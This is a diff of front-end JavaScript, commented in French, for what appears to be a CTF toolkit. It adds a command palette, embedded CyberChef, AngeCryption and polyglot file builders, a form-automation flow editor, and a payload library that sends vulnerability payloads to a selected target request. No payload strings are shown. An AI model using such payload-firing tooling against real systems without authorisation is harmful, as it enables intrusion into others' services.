+        if (tl.startsWith(q)) s += 100; else if (tl.includes(q)) s += 60;
+        if (e.sub.toLowerCase().includes(q)) s += 15;
+        if (e.ctx.toLowerCase().includes(q)) s += 8;
+        return { e, s };
+      }).sort((a, b) => b.s - a.s).slice(0, 50).map(x => x.e);
+  }
+
+  function render() {
+    if (!results.length) {
+      list.innerHTML = `<div class="tp-empty">Aucun outil pour « ${escapeHtml(input.value.trim())} »</div>`;
+      return;
+    }
+    list.innerHTML = results.map((e, i) => `
+      <button type="button" class="tp-row${i === sel ? " sel" : ""}" data-i="${i}">
+        <span class="tp-row-main">
+          <span class="tp-row-title">${escapeHtml(e.title)}</span>
+          ${e.sub ? `<span class="tp-row-sub">${escapeHtml(e.sub)}</span>` : ""}
+        </span>
+        <span class="tp-row-tab">${escapeHtml(TAB_LABEL[e.vid])}</span>
+      </button>`).join("");
+    const cur = list.querySelector(".tp-row.sel");
+    if (cur) cur.scrollIntoView({ block: "nearest" });
+  }
+
+  function activate(e) {
+    close();
+    if (typeof switchTab === "function") switchTab(e.vid);
+    const el = e.el;
+    const panel = el.closest(".web-tool-panel");
+    if (panel && !el.classList.contains("web-tool-btn") && panel.dataset.panel && typeof showWebTool === "function") {
+      showWebTool(panel.dataset.panel);
+    }
+    if (el.classList.contains("web-tool-btn") && typeof showWebTool === "function") showWebTool(el.dataset.tool);
+    setTimeout(() => {
+      el.scrollIntoView({ behavior: "smooth", block: "center" });
+      el.classList.remove("tool-hit"); void el.offsetWidth; el.classList.add("tool-hit");
+      setTimeout(() => el.classList.remove("tool-hit"), 1800);
+    }, 130);
+  }
+
+  function open() {
+    index = buildIndex();
+    overlay.hidden = false;
+    document.body.classList.add("palette-open");
+    input.value = ""; results = search(""); sel = 0; render();
+    requestAnimationFrame(() => input.focus());
+  }
+  function close() {
+    overlay.hidden = true;
+    document.body.classList.remove("palette-open");
+  }
+
+  input.addEventListener("input", () => { results = search(input.value); sel = 0; render(); });
+  input.addEventListener("keydown", (ev) => {
+    if (ev.key === "ArrowDown") { ev.preventDefault(); sel = Math.min(sel + 1, results.length - 1); render(); }
+    else if (ev.key === "ArrowUp") { ev.preventDefault(); sel = Math.max(sel - 1, 0); render(); }
+    else if (ev.key === "Enter") { ev.preventDefault(); if (results[sel]) activate(results[sel]); }
+    else if (ev.key === "Escape") { ev.preventDefault(); close(); }
+  });
+  list.addEventListener("click", (ev) => {
+    const row = ev.target.closest(".tp-row");
+    if (row) activate(results[+row.dataset.i]);
+  });
+  list.addEventListener("mousemove", (ev) => {
+    const row = ev.target.closest(".tp-row");
+    if (row && +row.dataset.i !== sel) { sel = +row.dataset.i; render(); }
+  });
+  overlay.addEventListener("mousedown", (ev) => { if (ev.target === overlay) close(); });
+  $("#tool-search-open").addEventListener("click", open);
+
+  document.addEventListener("keydown", (ev) => {
+    const typing = /^(INPUT|TEXTAREA|SELECT)$/.test(document.activeElement.tagName) || document.activeElement.isContentEditable;
+    if ((ev.ctrlKey || ev.metaKey) && ev.key.toLowerCase() === "k") { ev.preventDefault(); overlay.hidden ? open() : close(); }
+    else if (ev.key === "/" && !typing && overlay.hidden && !document.body.classList.contains("onboarding-active")) { ev.preventDefault(); open(); }
+  });
+})();
+
+// ── CyberChef intégré (build local servi depuis vendor/cyberchef) ─────────
+// CyberChef lit le thème et l'entrée depuis le hash d'URL : #theme=dark et
+// #input=<base64 utf-8>. On recharge l'iframe avec le bon hash pour pousser
+// une donnée dedans, sans quitter l'appli ni être en ligne.
+function ccLoad(text) {
+  const b64 = text ? btoa(unescape(encodeURIComponent(text))) : "";
+  const hash = "#theme=dark" + (b64 ? "&input=" + encodeURIComponent(b64) : "");
+  $("#cc-frame").src = "vendor/cyberchef/index.html" + hash;
+  $("#cc-fullscreen").href = "vendor/cyberchef/index.html" + hash;
+}
+if ($("#btn-cc-load")) {
+  $("#btn-cc-load").addEventListener("click", () => ccLoad($("#cc-input").value));
+  $("#cc-input").addEventListener("keydown", (e) => { if (e.key === "Enter") ccLoad($("#cc-input").value); });
+  $("#btn-cc-from-crypto").addEventListener("click", () => {
+    const v = $("#crypto-input") ? $("#crypto-input").value : "";
+    $("#cc-input").value = v; ccLoad(v);
+  });
+  $("#btn-cc-reset").addEventListener("click", () => { $("#cc-frame").src = "vendor/cyberchef/index.html#theme=dark"; });
+}
+
+// ── Bibliothèque de payloads (outil web « payloads ») ─────────────────────
+// Liste de payloads prêts par type de faille : copier, ou envoyer direct sur
+// la cible active (remplace {PAYLOAD} dans le gabarit, tire la requête).
+(function payloadLibrary() {
+  const libEl = $("#payload-library");
+  if (!libEl) return;
+  let loaded = false;
+
+  async function load(q) {
+    try { render(await API.get("/api/web/payloads" + (q ? "?q=" + encodeURIComponent(q) : ""))); }
+    catch (e) { libEl.innerHTML = '<p class="muted">Erreur: ' + escapeHtml(e.message) + "</p>"; }
+  }
+  function render(data) {
+    const cats = data.categories || {};
+    const keys = Object.keys(cats);
+    if (!keys.length) { libEl.innerHTML = '<p class="muted">Aucun payload pour ce filtre.</p>'; return; }
+    libEl.innerHTML = keys.map(k => {
+      const c = cats[k];
+      const rows = c.payloads.map(p => `
+        <div class="pl-row">
+          <code class="pl-val">${escapeHtml(p.value)}</code>
+          <span class="pl-note">${escapeHtml(p.note)}</span>
+          <span class="pl-actions">
+            <button type="button" class="pl-copy" data-v="${encodeURIComponent(p.value)}">Copier</button>
+            ${k === "auth_headers" ? "" : `<button type="button" class="pl-send" data-v="${encodeURIComponent(p.value)}">Envoyer sur la cible</button>`}
+          </span>
+        </div>`).join("");
+      return `<div class="pl-cat"><div class="pl-cat-head"><b>${escapeHtml(c.label)}</b><span>${escapeHtml(c.when)}</span></div>${rows}</div>`;
+    }).join("");
+  }
+  function updateNote() {
+    const n = $("#payload-target-note");
+    if (!n) return;
+    n.innerHTML = webSelected
+      ? `Cible active : <b>${escapeHtml(webSelected.method)}</b> ${escapeHtml(webSelected.name)} — « Envoyer » remplace {PAYLOAD} et tire la requête.`
+      : `Aucune cible active : va dans « Analyser & choisir un point », choisis un point, puis reviens pour « Envoyer ». (Copier marche toujours.)`;
+  }
+
+  libEl.addEventListener("click", async (ev) => {
+    const copy = ev.target.closest(".pl-copy");
+    const send = ev.target.closest(".pl-send");
+    if (copy) {
+      const v = decodeURIComponent(copy.dataset.v);
+      try { await navigator.clipboard.writeText(v); copy.textContent = "Copié ✓"; setTimeout(() => (copy.textContent = "Copier"), 1200); } catch (e) {}
+      return;
+    }
+    if (send) {
+      const v = decodeURIComponent(send.dataset.v);
+      const out = $("#payload-send-output");
+      if (!webSelected) { out.textContent = "Choisis d'abord un point dans « Analyser & choisir un point »."; return; }
+      const enc = encodeURIComponent(v);
+      const url = webSelected.url_template.replace(/\{PAYLOAD\}/g, enc);
+      const data = webSelected.data_template ? webSelected.data_template.replace(/\{PAYLOAD\}/g, enc) : null;
+      out.textContent = "Envoi de la requête avec le payload…";
+      try {
+        out.textContent = formatResult(await API.post("/api/web/request", {
+          url, method: webSelected.method, data,
+          cookie: ($("#sqli-cookie") && $("#sqli-cookie").value) || null,
+          via_caido: (typeof viaCaido === "function" ? viaCaido() : false),
+        }));
+      } catch (e) { out.textContent = "Erreur: " + e.message; }
+    }
+  });
+
+  const btn = $('.web-tool-btn[data-tool="payloads"]');
+  if (btn) btn.addEventListener("click", () => { updateNote(); if (!loaded) { loaded = true; load(""); } });
+  const s = $("#payload-search");
+  if (s) { let tmr; s.addEventListener("input", () => { clearTimeout(tmr); tmr = setTimeout(() => load(s.value), 180); }); }
+})();
+
+// ── AngeCryption (steg) : déchiffrer un AES polyglotte ou en fabriquer un ──
+async function angeCall(kind) {
+  if (!requireChallenge()) return;
+  const relpath = selectedStegoFile();
+  if (!relpath) { alert("Choisis un fichier en haut."); return; }
+  const base = `/api/stego/${enc(state.ctf)}/${enc(state.cat)}/${enc(state.chall)}`;
+  const out = $("#ange-output");
+  out.textContent = "en cours…";
+  try {
+    if (kind === "decrypt") {
+      out.textContent = formatResult(await API.post(`${base}/angecryption-decrypt`,
+        { relpath, key: $("#ange-key").value, iv: $("#ange-iv").value || null, mode: $("#ange-mode").value }));
+    } else {
+      out.textContent = formatResult(await API.post(`${base}/angecryption-craft`,
+        { relpath, key: $("#ange-key").value, target: $("#ange-target").value }));
+    }
+  } catch (e) { out.textContent = "Erreur: " + e.message; }
+}
+if ($("#btn-ange-decrypt")) {
+  $("#btn-ange-decrypt").addEventListener("click", () => angeCall("decrypt"));
+  $("#btn-ange-craft").addEventListener("click", () => angeCall("craft"));
+}
+
+// ── Fabriquer un polyglotte : porteur + charge concaténés ─────────────────
+if ($("#btn-poly-build")) {
+  $("#btn-poly-build").addEventListener("click", async () => {
+    if (!requireChallenge()) return;
+    const carrier = $("#poly-carrier").value;
+    const payload = $("#poly-payload").value;
+    if (!carrier || !payload) { alert("Choisis un porteur et une charge."); return; }
+    const base = `/api/stego/${enc(state.ctf)}/${enc(state.cat)}/${enc(state.chall)}`;
+    const out = $("#poly-output");
+    out.textContent = "en cours…";
+    try {
+      out.textContent = formatResult(await API.post(`${base}/polyglot-build`,
+        { carrier_relpath: carrier, payload_relpath: payload, save_as: $("#poly-name").value || null }));
+    } catch (e) { out.textContent = "Erreur: " + e.message; }
+  });
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+// Prog > Page web : challenges servis en page HTML (QR sans repères à lire,
+// calcul à faire...) dont la réponse part dans un formulaire de la page.
+// Tableau d'étapes : des blocs posés librement (lire dans la page, valeur
+// fixe, calcul en blocs, écrire dans un champ, envoyer, résultat) reliés par
+// des flèches qui transportent la donnée. « Exécuter » fait tout côté
+// serveur dans la même session (/api/webprog/flow), assez vite pour les
+// challenges chronométrés.
+// ═══════════════════════════════════════════════════════════════════════
+const WP_TYPES = {
+  read:   { label: "Lire dans la page", color: "#e8590c", ins: 0, col: 0 },
+  const:  { label: "Valeur fixe", color: "#868e96", ins: 0, col: 0 },
+  calc:   { label: "Calcul", color: "#7048e8", ins: "many", col: 1 },
+  write:  { label: "Écrire dans un champ", color: "#2f9e44", ins: 1, col: 2 },
+  submit: { label: "Envoyer le formulaire", color: "#c2255c", ins: "many", col: 3 },
+  result: { label: "Résultat", color: "#1c7ed6", ins: 1, col: 3, noOut: true },
+};
+const WP_NODE_W = 224, WP_COL_X = [16, 272, 528, 784];
+const wp = { sid: "", url: "", html: "", images: {}, graph: null, sel: null, pick: { mode: "qr", node: null }, runs: {}, loaded: false };
+
+function wpId() { return "n" + Date.now().toString(36) + Math.random().toString(36).slice(2, 6); }
+function wpNode(id) { return wp.graph.nodes.find(n => n.id === id); }
+function wpUniq(base, self) {
+  const taken = (nm) => wp.graph.nodes.some(n => n !== self && n.name === nm);
+  if (!taken(base)) return base;
+  for (let i = 2; ; i++) if (!taken(base + i)) return base + i;
+}
+function wpInputs(id) { return wp.graph.links.filter(l => l.to === id).map(l => wpNode(l.from)).filter(Boolean); }
+
+// ── sauvegarde par challenge ──
+function wpStoreKey() { return state.chall ? `ctftk-webprog:${state.ctf}/${state.cat}/${state.chall}` : "ctftk-webprog:_"; }
+function wpCleanNode(n) {
+  if (!n.rule) return { ...n };
+  const { vars, _onChange, _noVarHint, ...rule } = n.rule;
+  return { ...n, rule };
+}
+function wpSave() {
+  try {
+    localStorage.setItem(wpStoreKey(), JSON.stringify({
+      v: 2, url: $("#wp-url").value.trim(), graph: { nodes: wp.graph.nodes.map(wpCleanNode), links: wp.graph.links },
+      rounds: $("#wp-rounds").value, stop: $("#wp-stop").value,
+    }));
+  } catch { /* stockage plein ou interdit */ }
+}
+function wpLoad() {
+  let c = null;
+  try { c = JSON.parse(localStorage.getItem(wpStoreKey()) || "null"); } catch { c = null; }
+  wp.graph = { nodes: [], links: [] };
+  wp.runs = {}; wp.sel = null; wp.loaded = true;
+  if (c && c.v === 2 && c.graph) wp.graph = { nodes: c.graph.nodes || [], links: c.graph.links || [] };
+  else if (c && c.v === 1) wpMigrate(c);
+  if (c && c.url) $("#wp-url").value = c.url;
+  if (c && c.rounds) $("#wp-rounds").value = c.rounds;
+  if (c && c.stop) $("#wp-stop").value = c.stop;
+  wpRender();
+}
+// Ancien réglage (variables + réponse + champ) -> blocs reliés.
+function wpMigrate(c) {
+  const g = wp.graph;
+  const reads = (c.vars || []).map((v, i) => {
+    const n = { id: wpId(), type: "read", x: WP_COL_X[0], y: 16 + i * 170, name: v.name, kind: v.kind || "text", sel: v.sel, desc: v.desc, filter: v.filter || "", format: v.format || "", regex: v.regex || "", all: !!v.all };
+    g.nodes.push(n); return n;
+  });
+  let src = null;
+  const tree = c.rule && c.rule.blockTree;
+  if (tree && tree.t === "var") src = reads.find(r => r.name === tree.name) || null;
+  else if (tree) {
+    const calc = { id: wpId(), type: "calc", x: WP_COL_X[1], y: 16, name: "calc", rule: { ...c.rule }, formula: c.rule.formula || "" };
+    g.nodes.push(calc); reads.forEach(r => g.links.push({ from: r.id, to: calc.id })); src = calc;
+  }
+  if (c.target) {
+    const w = { id: wpId(), type: "write", x: WP_COL_X[2], y: 16, sel: c.target.sel, desc: c.target.desc };
+    g.nodes.push(w); if (src) g.links.push({ from: src.id, to: w.id });
+    const s = { id: wpId(), type: "submit", x: WP_COL_X[3], y: 16, sel: c.submit ? c.submit.sel : null, desc: c.submit ? c.submit.desc : "" };
+    const r = { id: wpId(), type: "result", x: WP_COL_X[3], y: 180 };
+    g.nodes.push(s, r); g.links.push({ from: w.id, to: s.id }, { from: s.id, to: r.id });
+  }
+}
+
+// ── sous-onglets Socket / Page web ──
+$$(".prog-subtab").forEach(b => b.addEventListener("click", () => {
+  $$(".prog-subtab").forEach(x => { const on = x === b; x.classList.toggle("on", on); x.setAttribute("aria-selected", on); });
+  $("#prog-sock").hidden = b.dataset.pane !== "sock";
+  $("#prog-web").hidden = b.dataset.pane !== "web";
+  if (b.dataset.pane === "web") { if (!wp.loaded) wpLoad(); else wpRender(); }
+}));
+
+// ── aperçu : copie inerte de la page + script de désignation ──
+const WP_PICKER = `(()=>{let h=null;
+const desc=t=>({tag:t.tagName.toLowerCase(),nth:+(t.dataset.wpn||0),id:t.id||"",name:t.getAttribute("name")||"",type:(t.getAttribute("type")||"").toLowerCase(),value:t.getAttribute("value")||"",src:t.getAttribute("src")||"",text:(t.innerText||t.textContent||"").trim().slice(0,600)});
+document.addEventListener("mouseover",e=>{if(h)h.removeAttribute("data-wp-hover");h=e.target;if(h&&h.setAttribute)h.setAttribute("data-wp-hover","")},true);
+document.addEventListener("click",e=>{e.preventDefault();e.stopPropagation();if(e.target&&e.target.tagName)parent.postMessage({wpPick:desc(e.target)},"*")},true);
+document.addEventListener("submit",e=>e.preventDefault(),true);
+window.addEventListener("message",e=>{const m=e.data&&e.data.wpMarks;if(!m)return;
+document.querySelectorAll("[data-wp-mark]").forEach(n=>n.removeAttribute("data-wp-mark"));
+for(const k of m){const n=[...document.getElementsByTagName(k.tag)].find(x=>x.dataset.wpn===String(k.nth));if(n){n.setAttribute("data-wp-mark",k.label);n.style.setProperty("--wpc",k.color)}}});
+})();`;
+const WP_PICK_CSS = `[data-wp-hover]{outline:2px dashed #f59f00!important;outline-offset:1px;cursor:crosshair!important}
+[data-wp-mark]{outline:3px solid var(--wpc,#e8590c)!important;outline-offset:2px}`;
+
+function wpBuildDoc(html, url, images) {
+  const doc = new DOMParser().parseFromString(html || "", "text/html");
+  // numéros « n-ième <tag> du document » posés AVANT de retirer quoi que ce
+  // soit : ils doivent correspondre à ceux du serveur (html_dom.Dom.find)
+  const cnt = {};
+  doc.querySelectorAll("*").forEach(n => { const t = n.tagName.toLowerCase(); cnt[t] = cnt[t] || 0; n.setAttribute("data-wpn", cnt[t]++); });
+  // contenu NON fiable (site cible) : scripts, cadres, redirections et
+  // gestionnaires on* retirés ; le cadre est en plus sandboxé sans same-origin
+  doc.querySelectorAll("script, noscript, iframe, frame, frameset, object, embed, applet, base, meta[http-equiv]").forEach(n => n.remove());
+  doc.querySelectorAll("*").forEach(n => {
+    for (const a of [...n.attributes]) {
+      if (/^on/i.test(a.name) || (/^(href|src|action|formaction|xlink:href)$/i.test(a.name) && /^\s*javascript:/i.test(a.value))) n.removeAttribute(a.name);
+    }
+  });
+  // images vues par la session de l'outil (le QR affiché = celui qui sera lu)
+  doc.querySelectorAll("img[src]").forEach(n => { const s = n.getAttribute("src"); if (images && images[s]) n.setAttribute("src", images[s]); });
+  const base = doc.createElement("base"); base.setAttribute("href", url || "about:blank");
+  doc.head.prepend(base);
+  const st = doc.createElement("style"); st.textContent = WP_PICK_CSS; doc.head.appendChild(st);
+  const sc = doc.createElement("script"); sc.textContent = WP_PICKER; doc.body.appendChild(sc);
+  return "<!DOCTYPE html>" + doc.documentElement.outerHTML;
+}
+function wpShowPage() {
+  const f = $("#wp-frame");
+  $("#wp-frame-empty").hidden = !!wp.html;
+  f.hidden = !wp.html;
+  if (wp.html) {
+    f.onload = () => wpMarks();
+    f.srcdoc = wpBuildDoc(wp.html, wp.url, wp.images);
+  }
+}
+function wpMarks() {
+  const marks = [];
+  wp.graph?.nodes.forEach(n => {
+    if (n.sel && ["read", "write", "submit"].includes(n.type))
+      marks.push({ tag: n.sel.tag, nth: n.sel.nth, label: n.name || WP_TYPES[n.type].label, color: WP_TYPES[n.type].color });
+  });
+  try { $("#wp-frame").contentWindow.postMessage({ wpMarks: marks }, "*"); } catch { /* cadre pas prêt */ }
+}
+
+// 404/405 sur /api/webprog : le serveur lancé est antérieur à cet onglet
+function wpErr(e) {
+  return /^40[45]\b/.test(e.message) ? "le serveur de l'outil n'est pas à jour : redémarre-le (ctf-toolkit), puis recharge cette page"
+    : "échec : " + e.message;
+}
+async function wpLoadPage() {
+  if (!wp.loaded) wpLoad();
+  const btn = $("#btn-wp-load");
+  const url = $("#wp-url").value.trim();
+  if (!url) { $("#wp-status").textContent = "colle d'abord l'URL du challenge"; $("#wp-url").focus(); return; }
+  setBtnPhase(btn, "busy");
+  try {
+    const d = await API.post("/api/webprog/load", { url, sid: wp.sid });
+    Object.assign(wp, { sid: d.sid, url: d.url, html: d.html, images: d.images || {} });
+    $("#wp-status").textContent = `HTTP ${d.status} · ${d.ms} ms · ${d.cookies.length} cookie(s) de session`;
+    wpShowPage(); wpSave();
+    setBtnPhase(btn, "ok");
+    // valeurs à jour pour les blocs déjà posés (QR de cette page-ci)
+    if (wp.graph.nodes.length) wpRun(false, true);
+  } catch (e) {
+    $("#wp-status").textContent = wpErr(e);
+    setBtnPhase(btn, "err");
+  }
+}
+$("#btn-wp-load").addEventListener("click", wpLoadPage);
+$("#wp-url").addEventListener("keydown", (e) => { if (e.key === "Enter") { e.preventDefault(); wpLoadPage(); } });
+
+// ── désignation dans l'aperçu ──
+$$(".wp-pick").forEach(b => b.addEventListener("click", () => wpSetMode(b.dataset.mode)));
+function wpSetMode(m, nodeId = null) {
+  wp.pick = { mode: m, node: nodeId };
+  $$(".wp-pick").forEach(x => x.classList.toggle("on", x.dataset.mode === m));
+  $$(".wp-node").forEach(x => x.classList.toggle("picking", x.dataset.id === nodeId));
+}
+function wpSelOf(p) {
+  const sel = { tag: p.tag, nth: p.nth };
+  if (p.id) sel.id = p.id;
+  if (p.name) sel.name = p.name;
+  return sel;
+}
+function wpDescribe(p) {
+  const what = { img: "image", input: "champ", textarea: "zone de texte", select: "liste", button: "bouton", form: "formulaire" }[p.tag] || `<${p.tag}>`;
+  const who = p.name ? ` « ${p.name} »` : p.id ? ` #${p.id}` : ` n°${p.nth + 1}`;
+  return what + who;
+}
+function wpNotice(msg, bad = true) {
+  $("#wp-result").innerHTML = `<div class="wp-note${bad ? " bad" : ""}">${escapeHtml(msg)}</div>`;
+}
+window.addEventListener("message", (e) => {
+  const f = $("#wp-frame");
+  if (!f || e.source !== f.contentWindow || !e.data || typeof e.data.wpPick !== "object") return;
+  const p = e.data.wpPick;
+  // le cadre est hostile en théorie : on ne garde que des champs simples
+  const pick = { tag: String(p.tag || "").toLowerCase().slice(0, 20), nth: Math.max(0, parseInt(p.nth, 10) || 0), id: String(p.id || "").slice(0, 200),
+    name: String(p.name || "").slice(0, 200), type: String(p.type || "").slice(0, 20), value: String(p.value || "").slice(0, 500),
+    src: String(p.src || ""), text: String(p.text || "").slice(0, 600) };
+  if (!/^[a-z][a-z0-9-]*$/.test(pick.tag)) return;
+  wpPicked(pick);
+});
+const wpIsField = (p) => ["input", "textarea", "select"].includes(p.tag) && !["submit", "button", "image"].includes(p.type);
+const wpIsButton = (p) => p.tag === "button" || (p.tag === "input" && ["submit", "image", "button"].includes(p.type));
+
+function wpPicked(p) {
+  const target = wp.pick.node ? wpNode(wp.pick.node) : null;
+  const mode = target ? ({ read: target.kind === "qr" ? "qr" : "text", write: "field", submit: "submit" }[target.type] || wp.pick.mode) : wp.pick.mode;
+  if (mode === "qr" && p.tag !== "img") { wpNotice("Pour un QR, clique sur l'image elle-même (balise <img>)."); return; }
+  if (mode === "field" && !wpIsField(p)) { wpNotice("Clique sur le champ de saisie du formulaire (<input>, <textarea>)."); return; }
+  if (mode === "field" && !p.name) { wpNotice("Ce champ n'a pas d'attribut name : le formulaire ne l'enverrait pas."); return; }
+  if (mode === "submit" && !wpIsButton(p)) { wpNotice("Clique sur le bouton qui envoie le formulaire."); return; }
+  let n = target;
+  if (mode === "qr" || mode === "text") {
+    if (!n) n = wpAddNode("read", { kind: mode, name: wpUniq(mode === "qr" ? "qr" : (/^-?\d+$/.test(p.text) ? "n" : "texte")) });
+    Object.assign(n, { sel: wpSelOf(p), desc: wpDescribe(p) });
+    if (mode === "qr") wpQrPreview(n, p.src);
+    else wp.runs[n.id] = { ok: true, raw: p.tag === "input" || p.tag === "textarea" ? p.value : p.text };
+    if (!target) wpSetMode("field");
+  } else if (mode === "field") {
+    if (!n) {
+      n = wpAddNode("write");
+      wpAutoWire(n);
+    }
+    Object.assign(n, { sel: wpSelOf(p), desc: wpDescribe(p) });
+  } else if (mode === "submit") {
+    n = n || wp.graph.nodes.find(x => x.type === "submit") || wpAddNode("submit");
+    Object.assign(n, { sel: wpSelOf(p), desc: wpDescribe(p) + (p.value ? ` (« ${p.value} »)` : "") });
+  }
+  if (target) wpSetMode(wp.pick.mode);
+  $("#wp-result").innerHTML = "";
+  wp.sel = n ? n.id : wp.sel;
+  wpSave(); wpRender();
+}
+// Un nouveau champ à remplir : reçoit la dernière donnée « libre » (calcul,
+// sinon lecture) et part vers Envoyer -> Résultat (créés au besoin).
+function wpAutoWire(w) {
+  const g = wp.graph;
+  const free = (t) => g.nodes.filter(x => x.type === t && !g.links.some(l => l.from === x.id)).pop();
+  const src = free("calc") || free("read") || free("const");
+  if (src) g.links.push({ from: src.id, to: w.id });
+  let s = g.nodes.find(x => x.type === "submit");
+  if (!s) s = wpAddNode("submit");
+  g.links.push({ from: w.id, to: s.id });
+  if (!g.nodes.some(x => x.type === "result")) {
+    const r = wpAddNode("result");
+    g.links.push({ from: s.id, to: r.id });
+  }
+}
+async function wpQrPreview(n, src) {
+  wp.runs[n.id] = { busy: true };
+  wpRenderBoard();
+  try {
+    const d = await API.post("/api/webprog/qr", { sid: wp.sid, src });
+    wp.runs[n.id] = d.ok ? { ok: true, raw: d.text, repaired: d.repaired } : { ok: false, error: d.error || "QR non décodé" };
+  } catch (e) { wp.runs[n.id] = { ok: false, error: wpErr(e) }; }
+  wpRenderBoard();
+}
+
+// ── blocs ──
+function wpAddNode(type, extra = {}) {
+  const def = WP_TYPES[type];
+  const col = def.col;
+  let y = 16;
+  wp.graph.nodes.filter(n => WP_TYPES[n.type]?.col === col).forEach(n => {
+    const el = document.querySelector(`.wp-node[data-id="${n.id}"]`);
+    y = Math.max(y, n.y + (el ? el.offsetHeight : 150) + 16);
+  });
+  const n = { id: wpId(), type, x: WP_COL_X[col], y, ...extra };
+  if (type === "read") Object.assign(n, { kind: n.kind || "text", filter: "", format: "", name: n.name || wpUniq("texte") });
+  if (type === "const") Object.assign(n, { name: wpUniq("x"), value: "" });
+  if (type === "calc") Object.assign(n, { name: wpUniq("calc"), rule: { blockTree: null, blockLoose: [], answerPos: { x: 16, y: 16 }, formula: "", script: "", useBlocks: true }, formula: "" });
+  wp.graph.nodes.push(n);
+  return n;
+}
+function wpCalcRule(n) {
+  const r = n.rule;
+  r.vars = wpInputs(n.id).filter(x => x.name).map(x => ({ name: x.name }));
+  r.mode = "formula"; r.useBlocks = true;
+  r._noVarHint = "pas encore d'entrée : tire une flèche d'un bloc vers ce calcul";
+  r._onChange = () => {
+    const c = compileBlock(r.blockTree);
+    n.formula = c.ok ? c.s : "";
+    const code = document.querySelector(`.wp-node[data-id="${n.id}"] .wn-formula`);
+    if (code) { code.textContent = n.formula || "à composer…"; code.classList.toggle("bad", !c.ok); }
+    wpSave();
+  };
+  return r;
+}
+function wpApplyFilter(n, raw) {
+  if (raw === undefined || raw === null || !n.filter) return { val: raw };
+  try {
+    const m = String(raw).match(new RegExp(n.filter));
+    if (!m) return { err: "le filtre ne trouve rien" };
+    return { val: m.length > 1 ? m[1] : m[0] };
+  } catch { return { err: "filtre (regex) invalide" }; }
+}
+function wpValueHTML(n) {
+  const st = wp.runs[n.id];
+  if (!st) return `<span class="muted">${n.type === "result" ? "la réponse du site s'affichera ici" : "pas encore exécuté"}</span>`;
+  if (st.busy) return `<span class="muted">lecture…</span>`;
+  if (!st.ok) return `<span class="pv-miss">${escapeHtml(st.error || "erreur")}</span>`;
+  if (n.type === "read") {
+    const raw = st.raw ?? st.value;
+    const f = wpApplyFilter(n, raw);
+    const img = st.repaired ? `<img class="wp-qr-fix" src="${escapeHtml(st.repaired)}" alt="QR réparé" title="QR redessiné (repères remis)">` : "";
+    return `${img}<span class="wn-val-t"><span class="wp-raw">${escapeHtml(String(raw ?? "").slice(0, 200))}</span>` +
+      (n.filter ? (f.err ? ` <span class="pv-miss">→ ${escapeHtml(f.err)}</span>` : ` <span class="wp-arrow">→</span> <b class="wp-kept">${escapeHtml(String(f.val))}</b>`) : "") + `</span>`;
+  }
+  if (n.type === "result" || n.type === "submit") {
+    const flag = st.flag ? `<div class="wp-flag">flag : <code>${escapeHtml(st.flag)}</code></div>` : "";
+    return `${flag}<pre class="wn-resp">${escapeHtml(String(st.value ?? "").slice(0, 1500) || "(page vide)")}</pre>`;
+  }
+  return `<code class="wn-out">${escapeHtml(String(st.value ?? "").slice(0, 300))}</code>`;
+}
+function wpNodeBody(n) {
+  const pickBtn = (lab) => `<button type="button" class="btn-link wn-pick" title="puis clique dans l'aperçu de la page">${lab}</button>`;
+  const nameIn = `<input class="wn-name" value="${escapeHtml(n.name || "")}" spellcheck="false" aria-label="nom de la donnée" title="nom de la donnée (utilisé dans les calculs)">`;
+  if (n.type === "read") {
+    const kinds = [["qr", "QR / image"], ["text", "texte"], ["attr", "attribut"], ["regex", "regex dans la page"]];
+    return `<div class="wn-row">${nameIn}<select class="wn-kind" title="ce qu'on lit">${kinds.map(([k, l]) => `<option value="${k}"${n.kind === k ? " selected" : ""}>${l}</option>`).join("")}</select></div>
+      ${n.kind === "regex" ? `<input class="wn-regex" value="${escapeHtml(n.regex || "")}" placeholder="regex, ex: (\\d+) \\+ (\\d+)" spellcheck="false">`
+        : `<div class="wn-row"><span class="wn-where">${n.sel ? escapeHtml(n.desc || "élément") : '<span class="pv-miss">pas encore désigné</span>'}</span>${pickBtn(n.sel ? "changer" : "désigner")}</div>`}
+      ${n.kind === "attr" ? `<input class="wn-attr" value="${escapeHtml(n.attr || "")}" placeholder="attribut (value, href, data-…)" spellcheck="false">` : ""}
+      <input class="wn-filter" value="${escapeHtml(n.filter || "")}" placeholder="ne garder que (regex), ex: is (.+)" spellcheck="false" title="regex appliquée à la valeur lue ; le 1er groupe ( ) est gardé">
+      <select class="wn-format" title="transformer la valeur">${PWN_FORMATS.map(([v, l]) => `<option value="${v}"${(n.format || "") === v ? " selected" : ""}>${escapeHtml(l)}</option>`).join("")}</select>`;
+  }
+  if (n.type === "const") return `${nameIn}<input class="wn-value" value="${escapeHtml(n.value ?? "")}" placeholder="valeur" spellcheck="false">`;
+  if (n.type === "calc") {
+    const ins = wpInputs(n.id).map(x => x.name).filter(Boolean);
+    return `<div class="wn-row">${nameIn}</div>
+      <div class="wn-ins">entrées : ${ins.length ? ins.map(x => `<b>${escapeHtml(x)}</b>`).join(", ") : '<span class="pv-miss">aucune flèche</span>'}</div>
+      <code class="wn-formula${n.formula ? "" : " bad"}">${escapeHtml(n.formula || "à composer…")}</code>
+      <button type="button" class="btn-link wn-edit">composer avec les blocs</button>`;
+  }
+  if (n.type === "write") return `<div class="wn-row"><span class="wn-where">${n.sel ? escapeHtml(n.desc || "champ") : '<span class="pv-miss">pas encore de champ</span>'}</span>${pickBtn(n.sel ? "changer" : "désigner")}</div>`;
+  if (n.type === "submit") return `<div class="wn-row"><span class="wn-where">${n.sel ? "en cliquant " + escapeHtml(n.desc || "le bouton") : '<span class="muted">formulaire du champ rempli</span>'}</span>${pickBtn(n.sel ? "changer" : "bouton…")}${n.sel ? '<button type="button" class="btn-link wn-unsel">oublier</button>' : ""}</div>`;
+  return "";
+}
+function wpNodeHTML(n) {
+  const def = WP_TYPES[n.type] || { label: n.type, color: "#888" };
+  return `<div class="wp-node t-${n.type}${wp.sel === n.id ? " sel" : ""}${wp.pick.node === n.id ? " picking" : ""}" data-id="${n.id}" style="left:${Math.round(n.x)}px;top:${Math.round(n.y)}px;--nc:${def.color}">
+    <div class="wp-node-h" title="attrape ici pour déplacer"><span class="wp-node-t">${escapeHtml(def.label)}</span><button type="button" class="wp-node-del" title="supprimer ce bloc" aria-label="supprimer">×</button></div>
+    <div class="wp-node-b">${wpNodeBody(n)}</div>
+    <div class="wp-node-v">${wpValueHTML(n)}</div>
